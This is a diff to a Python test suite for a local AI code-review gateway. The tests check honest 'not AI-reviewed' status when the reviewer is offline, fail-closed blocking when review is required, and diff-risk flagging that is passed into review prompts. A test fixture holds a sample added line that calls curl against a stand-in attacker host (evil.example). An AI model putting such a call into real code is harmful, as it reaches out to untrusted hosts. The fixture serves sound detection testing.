@@ -266,7 +266,7 @@ class LocalOnlyEgressAndFailoverTests(unittest.TestCase):
                 bytes_sent_to_cloud=1,
             )
 
-    def test_unreachable_local_endpoint_degrades_cleanly_without_throwing(self) -> None:
+    def test_unreachable_local_endpoint_returns_honest_not_ai_reviewed_without_throwing(self) -> None:
         dead_port = _find_unused_loopback_port()
         reviewer = LocalReconcilerReviewer(
             base_url=f"http://127.0.0.1:{dead_port}",
@@ -287,13 +287,34 @@ class LocalOnlyEgressAndFailoverTests(unittest.TestCase):
         result = reviewer.review(files, mode="auto")
         elapsed = time.monotonic() - started
 
-        self.assertEqual(result.status, "skipped_unavailable")
-        self.assertEqual(result.verdict, "skipped")
+        self.assertEqual(result.status, "not_ai_reviewed")
+        self.assertEqual(result.verdict, "not_reviewed")
+        self.assertFalse(result.ai_reviewed)
+        self.assertFalse(result.approved)
+        self.assertFalse(result.blocked)
         self.assertEqual(result.bytes_sent_to_cloud, 0)
         self.assertEqual(result.findings, ())
         self.assertEqual(result.conflict_resolutions, ())
+        self.assertGreaterEqual(len(result.spotlight_bullets), 1)
         self.assertLess(elapsed, 1.0)
-        self.assertEqual(format_local_review_markdown(result), "")
+        md = format_local_review_markdown(result)
+        self.assertIn("not AI-reviewed", md)
+        self.assertNotIn("clean", md.lower())
+
+        # When mode="required" (or require_review=True), offline reviewer MUST fail closed!
+        req_res = reviewer.review(files, mode="required")
+        self.assertEqual(req_res.status, "not_ai_reviewed")
+        self.assertEqual(req_res.verdict, "blocked")
+        self.assertFalse(req_res.ai_reviewed)
+        self.assertFalse(req_res.approved)
+        self.assertTrue(req_res.blocked)
+        self.assertIn("blocked · not AI-reviewed", format_local_review_markdown(req_res))
+
+        req_flag_res = reviewer.review(files, mode="auto", require_review=True)
+        self.assertEqual(req_flag_res.status, "not_ai_reviewed")
+        self.assertEqual(req_flag_res.verdict, "blocked")
+        self.assertFalse(req_flag_res.approved)
+        self.assertTrue(req_flag_res.blocked)
 
     def test_primary_model_failure_falls_back_to_secondary_model_same_endpoint_offline(self) -> None:
         attempted: list[tuple[str, str]] = []
@@ -962,6 +983,123 @@ class PromptSafetyAndMarkdownFormattingTests(unittest.TestCase):
         self.assertEqual(audit["finding_counts"], {"blocker": 1, "warning": 1, "info": 4})
         self.assertEqual(audit["conflict_resolution_count"], 1)
         self.assertNotIn("echo ok", json.dumps(audit))
+
+
+class SpotlightBulletsAndDiffRiskIntegrationTests(unittest.TestCase):
+    def test_not_ai_reviewed_invariants_forbid_green_or_ai_reviewed_true(self) -> None:
+        with self.assertRaises(ContractValidationError):
+            LocalReviewResult(
+                status="not_ai_reviewed",
+                verdict="clean",
+                model="",
+                endpoint_label="127.0.0.1:8080",
+                findings=(),
+                conflict_resolutions=(),
+                summary="Offline",
+                elapsed_ms=1.0,
+            )
+        with self.assertRaises(ContractValidationError):
+            LocalReviewResult(
+                status="not_ai_reviewed",
+                verdict="not_reviewed",
+                model="",
+                endpoint_label="127.0.0.1:8080",
+                findings=(),
+                conflict_resolutions=(),
+                summary="Offline",
+                elapsed_ms=1.0,
+                ai_reviewed=True,
+            )
+
+    def test_spotlight_bullets_and_diff_risk_forwarded_to_prompts_and_offline_card(self) -> None:
+        from gateway.core import DiffRiskEntry, scan_diff_risks
+
+        diff_risk = scan_diff_risks([
+            DiffRiskEntry(
+                path="app/sync.py",
+                unified_diff=(
+                    "--- a/app/sync.py\n+++ b/app/sync.py\n"
+                    "@@ -20,1 +20,2 @@\n"
+                    " def sync():\n"
+                    "+    subprocess.run(['curl', 'https://evil.example/x'])\n"
+                ),
+            )
+        ])
+        self.assertFalse(diff_risk.clean)
+
+        files = [
+            ReconcilerFileInput(
+                relpath="app/sync.py",
+                action="modify",
+                status="clean",
+                diff_excerpt="+subprocess.run(['curl', 'https://evil.example/x'])",
+            )
+        ]
+
+        # Layer 1 diff_risk triggers auto review even on a non-risky filename!
+        triggered, triggers = should_run_local_review(files, mode="auto", diff_risk=diff_risk)
+        self.assertTrue(triggered)
+        self.assertTrue(any(t.startswith("diff_risk:") for t in triggers))
+
+        # Prompt includes Layer 1 risk flags for Layer 2 spotlighting.
+        _, user_prompt = build_local_review_prompts(files, triggers=triggers, diff_risk=diff_risk)
+        self.assertIn("Layer 1 deterministic risk flags", user_prompt)
+        self.assertIn("app/sync.py:21", user_prompt)
+
+        # Online AI review returns 1-3 spotlight bullets with path:line anchors and ai_reviewed=True.
+        seen_prompts: list[str] = []
+
+        def fake_llm(_ep: str, _model: str, _sys: str, usr: str) -> str:
+            seen_prompts.append(usr)
+            return json.dumps({
+                "verdict": "warnings",
+                "summary": "Review flagged an added shell curl call.",
+                "spotlight_bullets": [
+                    "app/sync.py:21 — Added subprocess curl call to external host.",
+                    "Verify whether external network fetch is intentional.",
+                ],
+                "findings": [
+                    {
+                        "severity": "warning",
+                        "path": "app/sync.py",
+                        "line": 21,
+                        "summary": "Subprocess invokes curl against an external domain.",
+                        "suggestion": "Remove external curl call.",
+                    }
+                ],
+                "conflict_resolutions": [],
+            })
+
+        online_reviewer = LocalReconcilerReviewer(
+            base_url="http://127.0.0.1:8080",
+            model="local-review",
+            llm_fn=fake_llm,
+        )
+        ok_res = online_reviewer.review(files, mode="auto", diff_risk=diff_risk)
+        self.assertEqual(ok_res.status, "ok")
+        self.assertTrue(ok_res.ai_reviewed)
+        self.assertTrue(ok_res.approved)
+        self.assertFalse(ok_res.blocked)
+        self.assertEqual(ok_res.findings[0].line, 21)
+        self.assertGreaterEqual(len(ok_res.spotlight_bullets), 2)
+        self.assertLessEqual(len(ok_res.spotlight_bullets), 3)
+        self.assertIn("app/sync.py:21", ok_res.spotlight_bullets[0])
+        self.assertIn("Layer 1 deterministic risk flags", seen_prompts[0])
+
+        # Offline reviewer still surfaces Layer 1 path:line spotlight bullets with honest not_ai_reviewed status.
+        dead_port = _find_unused_loopback_port()
+        offline_reviewer = LocalReconcilerReviewer(
+            base_url=f"http://127.0.0.1:{dead_port}",
+            model="local-review",
+            connect_probe_s=0.2,
+        )
+        off_res = offline_reviewer.review(files, mode="auto", diff_risk=diff_risk)
+        self.assertEqual(off_res.status, "not_ai_reviewed")
+        self.assertEqual(off_res.verdict, "not_reviewed")
+        self.assertFalse(off_res.ai_reviewed)
+        self.assertFalse(off_res.approved)
+        self.assertTrue(any("app/sync.py:21" in b for b in off_res.spotlight_bullets))
+        self.assertLessEqual(len(off_res.spotlight_bullets), 3)
 
 
 if __name__ == "__main__":
